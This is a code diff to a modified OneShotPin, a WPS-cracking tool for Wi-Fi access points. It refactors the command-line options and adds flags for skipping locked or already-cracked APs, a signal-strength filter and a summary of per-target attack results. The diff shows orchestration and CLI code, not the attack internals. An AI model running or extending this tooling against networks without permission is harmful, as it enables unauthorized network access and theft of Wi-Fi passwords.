@@ -1089,16 +943,9 @@ class WiFiScanner:
 
 
 def ifaceUp(iface, down=False):
-    if down:
-        action = 'down'
-    else:
-        action = 'up'
-    cmd = 'ip link set {} {}'.format(iface, action)
-    res = subprocess.run(cmd, shell=True, stdout=sys.stdout, stderr=sys.stdout)
-    if res.returncode == 0:
-        return True
-    else:
-        return False
+    action = 'down' if down else 'up'
+    res = subprocess.run('ip link set {} {}'.format(iface, action), shell=True, stdout=sys.stdout, stderr=sys.stdout)
+    return res.returncode == 0
 
 
 def die(msg):
@@ -1132,6 +979,9 @@ Advanced arguments:
     -r, --reverse-scan       : Reverse order of networks in the list of networks. Useful on small displays
     -v, --verbose            : Verbose output
     --target-delay=<n>       : Delay in seconds between queued targets [1.0]
+    --skip-locked            : Skip WPS locked APs during scan
+    --skip-stored            : Skip APs already in reports/stored.csv
+    --min-rssi=<dbm>         : Skip APs weaker than this RSSI (e.g. -75)
 
 Example:
     %(prog)s -i wlan0 -b 00:90:4C:C1:AC:21 -K
@@ -1144,86 +994,25 @@ if __name__ == '__main__':
     parser = argparse.ArgumentParser(
         description='OneShotPin 0.0.2 (c) 2017 rofl0r, modded by BiRi_B@B@',
         epilog='Example: %(prog)s -i wlan0 -b 00:90:4C:C1:AC:21 -K'
-        )
-
-    parser.add_argument(
-        '-i', '--interface',
-        type=str,
-        required=True,
-        help='Name of the interface to use'
-        )
-    parser.add_argument(
-        '-b', '--bssid',
-        type=str,
-        help='BSSID of the target AP (comma-separated supported)'
-        )
-    parser.add_argument(
-        '-p', '--pin',
-        type=str,
-        help='Use the specified pin (arbitrary string or 4/8 digit pin)'
-        )
-    parser.add_argument(
-        '-K', '--pixie-dust',
-        action='store_true',
-        help='Run Pixie Dust attack'
-        )
-    parser.add_argument(
-        '-F', '--pixie-force',
-        action='store_true',
-        help='Run Pixiewps with --force option (bruteforce full range)'
-        )
-    parser.add_argument(
-        '-X', '--show-pixie-cmd',
-        action='store_true',
-        help='Always print Pixiewps command'
-        )
-    parser.add_argument(
-        '-B', '--bruteforce',
-        action='store_true',
-        help='Run online bruteforce attack'
-        )
-    parser.add_argument(
-        '-d', '--delay',
-        type=float,
-        help='Set the delay between pin attempts'
-        )
-    parser.add_argument(
-        '-w', '--write',
-        action='store_true',
-        help='Write credentials to the file on success'
-        )
-    parser.add_argument(
-        '--iface-down',
-        action='store_true',
-        help='Down network interface when the work is finished'
-        )
-    parser.add_argument(
-        '--vuln-list',
-        type=str,
-        default=os.path.dirname(os.path.realpath(__file__)) + '/vulnwsc.txt',
-        help='Use custom file with vulnerable devices list'
     )
-    parser.add_argument(
-        '-l', '--loop',
-        action='store_true',
-        help='Run in a loop'
-    )
-    parser.add_argument(
-        '-r', '--reverse-scan',
-        action='store_true',
-        help='Reverse order of networks in the list of networks. Useful on small displays'
-    )
-    parser.add_argument(
-        '-v', '--verbose',
-        action='store_true',
-        help='Verbose output'
-        )
-    parser.add_argument(
-        '--target-delay',
-        type=float,
-        default=1.0,
-        help='Delay in seconds between targets in queue'
-    )
+    parser.add_argument('-i', '--interface', type=str, required=True, help='Name of the interface to use')
+    parser.add_argument('-b', '--bssid', type=str, help='BSSID of the target AP (comma-separated supported)')
+    parser.add_argument('-p', '--pin', type=str, help='Use the specified pin (arbitrary string or 4/8 digit pin)')
+    parser.add_argument('-K', '--pixie-dust', action='store_true', help='Run Pixie Dust attack')
+    parser.add_argument('-F', '--pixie-force', action='store_true', help='Run Pixiewps with --force option (bruteforce full range)')
+    parser.add_argument('-X', '--show-pixie-cmd', action='store_true', help='Always print Pixiewps command')
+    parser.add_argument('-B', '--bruteforce', action='store_true', help='Run online bruteforce attack')
+    parser.add_argument('-d', '--delay', type=float, help='Set the delay between pin attempts')
+    parser.add_argument('-w', '--write', action='store_true', help='Write credentials to the file on success')
+    parser.add_argument('--iface-down', action='store_true', help='Down network interface when the work is finished')
+    parser.add_argument('--vuln-list', type=str, default=os.path.dirname(os.path.realpath(__file__)) + '/vulnwsc.txt', help='Use custom file with vulnerable devices list')
+    parser.add_argument('-l', '--loop', action='store_true', help='Run in a loop')
+    parser.add_argument('-r', '--reverse-scan', action='store_true', help='Reverse order of networks in the list of networks. Useful on small displays')
+    parser.add_argument('-v', '--verbose', action='store_true', help='Verbose output')
+    parser.add_argument('--target-delay', type=float, default=1.0, help='Delay in seconds between targets in queue')
+    parser.add_argument('--skip-locked', action='store_true', help='Skip WPS locked APs during scan')
+    parser.add_argument('--skip-stored', action='store_true', help='Skip APs already in reports/stored.csv')
+    parser.add_argument('--min-rssi', type=int, default=None, help='Skip APs weaker than this RSSI (e.g. -75)')
 
     args = parser.parse_args()
 
@@ -1231,11 +1020,11 @@ if __name__ == '__main__':
         die("The program requires Python 3.6 and above")
     if os.getuid() != 0:
         die("Run it as root")
-
     if not ifaceUp(args.interface):
         die('Unable to up interface "{}"'.format(args.interface))
 
     cli_targets = [x.strip().upper() for x in args.bssid.split(',') if x.strip()] if args.bssid else []
+    summary: List[Tuple[str, str, str]] = []
 
     while True:
         try:
@@ -1247,7 +1036,12 @@ if __name__ == '__main__':
                         vuln_list = file.read().splitlines()
                 except FileNotFoundError:
                     vuln_list = []
-                scanner = WiFiScanner(args.interface, vuln_list)
+                scanner = WiFiScanner(
+                    args.interface, vuln_list,
+                    min_rssi=args.min_rssi,
+                    skip_locked=args.skip_locked,
+                    skip_stored=args.skip_stored
+                )
                 if not args.loop:
                     print('[*] BSSID not specified (--bssid) — scanning for available networks')
                 targets = scanner.prompt_networks()
@@ -1256,28 +1050,27 @@ if __name__ == '__main__':
             for idx, (bssid, essid) in enumerate(targets, start=1):
                 print(f"\n=== [{idx}/{total}] Target: {essid or 'Unknown'} ({bssid}) ===")
                 companion = None
+                status = 'FAIL'
                 try:
-                    companion = Companion(
-                        args.interface, args.write,
-                        print_debug=args.verbose, auto_mode=(total > 1)
-                    )
+                    companion = Companion(args.interface, args.write, print_debug=args.verbose, auto_mode=(total > 1))
                     if args.bruteforce:
                         companion.smart_bruteforce(bssid, args.pin, args.delay)
+                        status = 'OK' if companion.connection_status.status == 'GOT_PSK' else 'FAIL'
                     else:
-                        companion.single_connection(
-                            bssid, args.pin, args.pixie_dust,
-                            args.show_pixie_cmd, args.pixie_force
-                        )
+                        ok = companion.single_connection(bssid, args.pin, args.pixie_dust, args.show_pixie_cmd, args.pixie_force)
+                        status = 'OK' if ok else 'FAIL'
                 except KeyboardInterrupt:
+                    status = 'SKIP'
                     print(f"\n[!] Skipped/aborted {bssid}")
                     if not args.loop:
                         raise
                 except Exception as exc:
+                    status = 'ERR'
                     print(f"[!] Error on {bssid}: {exc}")
                 finally:
                     if companion:
                         companion.cleanup()
-
+                summary.append((bssid, essid or 'Unknown', status))
                 if idx < total and args.target_delay > 0:
                     time.sleep(args.target_delay)
 
@@ -1289,11 +1082,15 @@ if __name__ == '__main__':
                 if input("\n[?] Exit the script (otherwise continue to AP scan)? [N/y] ").lower() == 'y':
                     print("Aborting…\nStay With\nTHBD")
                     break
-                else:
-                    cli_targets = []
+                cli_targets = []
             else:
                 print("\nAborting…\nStay With\nTHBD")
                 break
+
+    if summary:
+        print("\n--- Summary ---")
+        for bssid, essid, st in summary:
+            print(f"[{st}] {essid} ({bssid})")
 
     if args.iface_down:
         ifaceUp(args.interface, down=True)
